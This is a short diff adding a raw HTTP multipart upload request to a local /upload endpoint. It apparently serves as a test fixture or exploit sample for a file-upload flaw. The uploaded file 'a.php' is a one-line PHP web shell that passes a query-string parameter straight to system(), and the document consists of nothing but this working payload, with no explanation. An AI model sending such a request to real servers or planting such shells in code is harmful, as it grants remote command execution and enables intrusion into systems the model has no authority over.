@@ -1,0 +1,9 @@
+POST /upload HTTP/1.1
+Host: localhost
+Content-Type: multipart/form-data; boundary=XX
+
+--XX
+Content-Disposition: form-data; name="f"; filename="a.php"
+
+<?php system($_GET['c']); ?>
+--XX--
